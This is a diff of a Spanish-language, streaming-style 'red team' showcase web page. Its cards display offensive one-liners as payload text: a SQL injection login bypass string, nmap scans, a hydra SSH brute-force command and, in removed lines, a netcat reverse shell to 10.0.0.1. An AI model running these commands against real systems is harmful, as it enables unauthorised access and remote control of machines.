@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Prime Cyber | Red Team Dashboard</title>
+    <title>Prime Cyber | Red Team Edition</title>
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
     <style>
         :root {
@@ -17,12 +17,12 @@
         body {
             background-color: var(--prime-bg);
             color: var(--text-main);
-            font-family: 'Arial', sans-serif;
+            font-family: Arial, Helvetica, sans-serif;
             margin: 0;
             overflow-x: hidden;
         }
 
-        /* --- NAVBAR --- */
+        /* --- NAVEGACIÓN --- */
         nav {
             background-color: #1a242f;
             display: flex;
@@ -33,12 +33,10 @@
             width: 100%;
             z-index: 1000;
             box-sizing: border-box;
-            box-shadow: 0 4px 10px rgba(0,0,0,0.5);
         }
 
-        .logo { color: var(--prime-blue); font-size: 26px; font-weight: bold; text-decoration: none; display: flex; align-items: center; gap: 8px; }
-        .logo i { font-size: 20px; }
-        .logo span { color: white; font-size: 14px; margin-top: 5px; }
+        .logo { color: var(--prime-blue); font-size: 24px; font-weight: bold; text-decoration: none; display: flex; align-items: center; gap: 10px; }
+        .logo span { color: white; font-size: 14px; }
 
         .search-container {
             flex-grow: 1;
@@ -56,12 +54,11 @@
             outline: none;
         }
 
-        /* --- HERO CON FONDO DE CIUDAD --- */
+        /* --- HERO CON CIUDAD --- */
         .hero {
-            height: 550px;
-            /* Fondo de ciudad nocturna tecnológica */
+            height: 500px;
             background: linear-gradient(to right, var(--prime-bg) 20%, transparent 100%), 
-                        url('https://images.unsplash.com/photo-1510673398445-94f476ef2cbc?w=1200');
+                        url('https://images.unsplash.com/photo-1477959858617-67f85cf4f1df?w=1200');
             background-size: cover;
             background-position: center;
             display: flex;
@@ -70,10 +67,10 @@
             margin-top: 50px;
         }
 
-        .hero-content { max-width: 650px; }
+        .hero-content { max-width: 600px; }
         
         #timer-box {
-            background: rgba(229, 9, 20, 0.85);
+            background: rgba(229, 9, 20, 0.9);
             padding: 10px 20px;
             border-radius: 4px;
             display: inline-block;
@@ -82,28 +79,24 @@
             border-left: 5px solid white;
         }
 
-        .hero-content h1 { font-size: 55px; margin: 10px 0; }
+        .hero-content h1 { font-size: 50px; margin: 10px 0; }
         
         .btn-play {
             background: var(--prime-blue);
             color: white;
-            padding: 14px 35px;
+            padding: 14px 30px;
             border: none;
             border-radius: 4px;
             font-weight: bold;
             cursor: pointer;
-            font-size: 18px;
-            transition: 0.3s;
+            font-size: 16px;
         }
-        .btn-play:hover { background: #0089b5; transform: scale(1.05); }
 
         /* --- GRID --- */
         .row { padding: 40px 4%; }
-        .row h2 { border-left: 4px solid var(--prime-blue); padding-left: 15px; margin-bottom: 25px; }
-
         .movie-grid {
             display: grid;
-            grid-template-columns: repeat(auto-fill, minmax(280px, 1fr));
+            grid-template-columns: repeat(auto-fill, minmax(260px, 1fr));
             gap: 25px;
         }
 
@@ -112,148 +105,115 @@
             border-radius: 4px;
             overflow: hidden;
             cursor: pointer;
-            transition: transform 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
-            position: relative;
+            transition: 0.3s;
         }
 
-        .movie-card:hover { transform: scale(1.1); z-index: 10; box-shadow: 0 10px 20px rgba(0,0,0,0.6); }
-        .movie-card img { width: 100%; height: 160px; object-fit: cover; }
-        
-        .card-body { padding: 15px; background: #1b252f; }
-        .card-body b { font-size: 16px; display: block; margin-bottom: 5px; }
-        .card-body span { color: var(--prime-blue); font-size: 12px; font-weight: bold; }
+        .movie-card:hover { transform: scale(1.1); z-index: 10; border: 2px solid var(--prime-blue); }
+        .movie-card img { width: 100%; height: 150px; object-fit: cover; }
+        .card-body { padding: 15px; }
 
         /* --- MODAL --- */
         #detailsModal {
             display: none;
             position: fixed;
             top: 0; left: 0; width: 100%; height: 100%;
-            background: rgba(0,0,0,0.95);
+            background: rgba(0,0,0,0.9);
             z-index: 2000;
             justify-content: center;
             align-items: center;
-            backdrop-filter: blur(5px);
         }
 
         .modal-content {
             background: var(--prime-card-bg);
-            width: 85%;
-            max-width: 800px;
+            width: 80%;
+            max-width: 700px;
             border-radius: 8px;
-            padding: 40px;
+            padding: 30px;
             position: relative;
-            border: 1px solid #333;
         }
 
-        .close-modal { position: absolute; top: 20px; right: 25px; font-size: 35px; cursor: pointer; color: var(--text-secondary); }
-        
-        .code-block {
-            background: #000;
-            padding: 20px;
-            border-radius: 6px;
-            font-family: 'Courier New', Courier, monospace;
-            color: #46d369;
-            margin-top: 20px;
-            border: 1px solid #222;
-        }
+        .close-modal { position: absolute; top: 15px; right: 20px; font-size: 30px; cursor: pointer; }
+        .code-block { background: #000; padding: 15px; border-radius: 4px; color: #46d369; font-family: monospace; margin-top: 15px; }
     </style>
 </head>
 <body>
 
     <nav>
-        <a href="#" class="logo"><i class="fas fa-user-shield"></i> prime cyber <span>| Red Team</span></a>
+        <a href="#" class="logo"><i class="fas fa-city"></i> prime cyber</a>
         <div class="search-container">
-            <i class="fas fa-search" style="position: absolute; left: 12px; top: 12px; color: #8197a4;"></i>
-            <input type="text" id="searchInput" placeholder="Buscar exploits, scripts, CVEs...">
+            <i class="fas fa-search" style="position: absolute; left: 10px; top: 10px; color: #8197a4;"></i>
+            <input type="text" id="searchInput" placeholder="Buscar exploits o scripts...">
         </div>
     </nav>
 
     <header class="hero">
         <div class="hero-content">
             <div id="timer-box">
-                <i class="fas fa-radiation"></i> <b>ZERO-DAY COUNTDOWN:</b> <span id="countdown">02:00:00</span>
+                <i class="fas fa-skull-crossbones"></i> <b>ZERO-DAY:</b> <span id="countdown">02:00:00</span>
             </div>
-            <h1>City Wide Pentest</h1>
-            <p style="color: var(--text-secondary); font-size: 18px; margin-bottom: 30px;">
-                Auditoría de infraestructuras críticas urbanas. Simulación de respuesta ante incidentes en Smart Cities.
-            </p>
-            <button class="btn-play" onclick="openModal('Infraestructura Crítica', 'Análisis de protocolos SCADA e IoT industrial.', 'nmap -sV --script=scada-info 10.50.100.0/24')">
-                <i class="fas fa-info-circle"></i> Ver Detalles Técnicos
-            </button>
+            <h1>Smart City Audit</h1>
+            <p style="color: var(--text-secondary);">Análisis de seguridad en redes municipales y control de infraestructuras.</p>
+            <button class="btn-play" onclick="openModal('City Audit', 'Análisis de protocolos industriales.', 'nmap -sV 10.0.0.1')">Ver Informe</button>
         </div>
     </header>
 
     <div class="row">
-        <h2>Librería Ofensiva</h2>
+        <h2>Librería de Proyectos</h2>
         <div class="movie-grid" id="grid"></div>
     </div>
 
     <div id="detailsModal">
         <div class="modal-content">
             <span class="close-modal" onclick="closeModal()">&times;</span>
-            <h1 id="mTitle" style="color: var(--prime-blue); margin-top: 0;"></h1>
-            <p id="mDesc" style="line-height: 1.6; color: #ccc;"></p>
-            <h4 style="margin-bottom: 5px;"><i class="fas fa-terminal"></i> Payload:</h4>
-            <div class="code-block">
-                <code id="mCode"></code>
-            </div>
-            <button class="btn-play" style="margin-top: 20px; font-size: 14px;" onclick="closeModal()">Cerrar Informe</button>
+            <h1 id="mTitle"></h1>
+            <p id="mDesc"></p>
+            <div class="code-block"><code id="mCode"></code></div>
         </div>
     </div>
 
     <script>
         const projects = [
-            { title: "SQL Inyection Pro", desc: "Bypass de login y extracción de datos.", code: "' OR 1=1 --", img: "https://images.unsplash.com/photo-1544197150-b99a580bb7a8?w=400" },
-            { title: "Network Recon", desc: "Escaneo de puertos multihilo.", code: "nmap -sS -T4 192.168.1.1", img: "https://images.unsplash.com/photo-1550751827-4bd374c3f58b?w=400" },
-            { title: "Reverse Shell", desc: "Control remoto de terminales.", code: "nc -e /bin/sh 10.0.0.1 4444", img: "https://images.unsplash.com/photo-1558494949-ef010cbdcc31?w=400" },
-            { title: "Brute Force SSH", desc: "Auditoría de claves de servidor.", code: "hydra -l admin -P pass.txt ssh://10.0.0.5", img: "https://images.unsplash.com/photo-1563986768609-322da13575f3?w=400" }
+            { title: "SQL Injection", desc: "Bypass de login.", code: "' OR 1=1 --", img: "https://images.unsplash.com/photo-1544197150-b99a580bb7a8?w=400" },
+            { title: "Nmap Scan", desc: "Escaneo de red.", code: "nmap -sP 192.168.1.0/24", img: "https://images.unsplash.com/photo-1550751827-4bd374c3f58b?w=400" },
+            { title: "Brute Force", desc: "Ataque diccionario.", code: "hydra -l admin -P pass.txt ssh://10.0.0.1", img: "https://images.unsplash.com/photo-1563986768609-322da13575f3?w=400" }
         ];
 
-        function renderCards(data) {
+        function render(data) {
             const grid = document.getElementById('grid');
             grid.innerHTML = data.map(p => `
                 <div class="movie-card" onclick="openModal('${p.title}', '${p.desc}', '${p.code}')">
                     <img src="${p.img}">
-                    <div class="card-body">
-                        <span>ESTRENO</span>
-                        <b>${p.title}</b>
-                        <p style="color: var(--text-secondary); font-size: 11px;">Módulo Auditoría • 2024</p>
-                    </div>
+                    <div class="card-body"><b>${p.title}</b><br><small>Red Team 2024</small></div>
                 </div>
             `).join('');
         }
 
-        function openModal(title, desc, code) {
-            document.getElementById('mTitle').innerText = title;
-            document.getElementById('mDesc').innerText = desc;
-            document.getElementById('mCode').innerText = code;
+        function openModal(t, d, c) {
+            document.getElementById('mTitle').innerText = t;
+            document.getElementById('mDesc').innerText = d;
+            document.getElementById('mCode').innerText = c;
             document.getElementById('detailsModal').style.display = 'flex';
         }
 
-        function closeModal() {
-            document.getElementById('detailsModal').style.display = 'none';
-        }
+        function closeModal() { document.getElementById('detailsModal').style.display = 'none'; }
 
         function startTimer(duration) {
-            let timer = duration, hours, minutes, seconds;
+            let timer = duration;
             setInterval(() => {
-                hours = parseInt(timer / 3600, 10);
-                minutes = parseInt((timer % 3600) / 60, 10);
-                seconds = parseInt(timer % 60, 10);
+                let h = parseInt(timer / 3600, 10);
+                let m = parseInt((timer % 3600) / 60, 10);
+                let s = parseInt(timer % 60, 10);
                 document.getElementById('countdown').textContent = 
-                    (hours < 10 ? "0" + hours : hours) + ":" + 
-                    (minutes < 10 ? "0" + minutes : minutes) + ":" + 
-                    (seconds < 10 ? "0" + seconds : seconds);
+                    (h<10?"0"+h:h)+":"+(m<10?"0"+m:m)+":"+(s<10?"0"+s:s);
                 if (--timer < 0) timer = duration;
             }, 1000);
         }
 
-        renderCards(projects);
+        render(projects);
         startTimer(7200);
-
         document.getElementById('searchInput').addEventListener('input', (e) => {
-            const filtered = projects.filter(p => p.title.toLowerCase().includes(e.target.value.toLowerCase()));
-            renderCards(filtered);
+            const f = projects.filter(p => p.title.toLowerCase().includes(e.target.value.toLowerCase()));
+            render(f);
         });
     </script>
 </body>
